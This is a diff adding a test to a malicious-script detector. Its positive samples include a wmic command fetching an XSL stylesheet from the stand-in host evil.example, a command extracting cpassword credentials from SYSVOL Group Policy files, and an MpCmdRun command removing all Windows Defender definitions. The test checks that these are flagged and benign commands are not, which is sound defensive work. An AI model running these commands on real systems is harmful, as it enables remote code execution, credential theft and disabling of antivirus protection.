@@ -1450,3 +1450,48 @@ def test_com_hijack_bits_ssh_and_lsass_api_rules_with_low_fp() -> None:
     empty = scripts._script_result_from_evidence([], "ps1", truncated=True)
     assert empty.score == 0.0 and empty.signals == [] and empty.evidence == []
     assert empty.reasons == ["脚本超过 4MB 文本上限，仅分析前 4MB"]
+
+
+def test_wmic_xsl_gpp_cpassword_and_defender_definitions_rules_with_low_fp() -> None:
+    positives = (
+        (
+            'wmic process get brief /format:"http://evil.example/x.xsl"\r\n',
+            "wmic-remote.bat",
+            "lolbin_wmic_xsl",
+        ),
+        (
+            'wmic process get brief /format:"C:\\temp\\x.xsl"\r\n',
+            "wmic-local.bat",
+            "lolbin_wmic_xsl",
+        ),
+        (
+            'type "\\\\dc\\SYSVOL\\corp\\Policies\\{G}\\Groups.xml" | findstr cpassword\r\n',
+            "gpp.bat",
+            "credential_gpp_cpassword",
+        ),
+        (
+            "C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\MpCmdRun.exe "
+            "-RemoveDefinitions -All\r\n",
+            "mpcmd.bat",
+            "defense_defender_definitions_remove",
+        ),
+    )
+    negatives = (
+        ("wmic process get brief /format:csv\r\n", "wmic-csv.bat", "lolbin_wmic_xsl"),
+        ("findstr cpassword C:\\notes.txt\r\n", "gpp-plain.bat", "credential_gpp_cpassword"),
+        ("MpCmdRun.exe -SignatureUpdate\r\n", "mpcmd-update.bat", "defense_defender_definitions_remove"),
+    )
+    for text, name, signal in positives:
+        py_result = scripts._analyze_python_text(text, scripts.guess_kind(text, "." + name.rsplit(".", 1)[1]))
+        assert signal in py_result.signals, (name, py_result.signals)
+        if _rust_script_ready():
+            rust_result = scripts.analyze(text.encode("utf-8"), name)
+            assert signal in rust_result.signals, (name, rust_result.signals)
+            assert rust_result.signals == py_result.signals, name
+    for text, name, signal in negatives:
+        py_result = scripts._analyze_python_text(text, scripts.guess_kind(text, "." + name.rsplit(".", 1)[1]))
+        assert signal not in py_result.signals, (name, py_result.signals)
+        if _rust_script_ready():
+            rust_result = scripts.analyze(text.encode("utf-8"), name)
+            assert signal not in rust_result.signals, (name, rust_result.signals)
+            assert rust_result.signals == py_result.signals, name
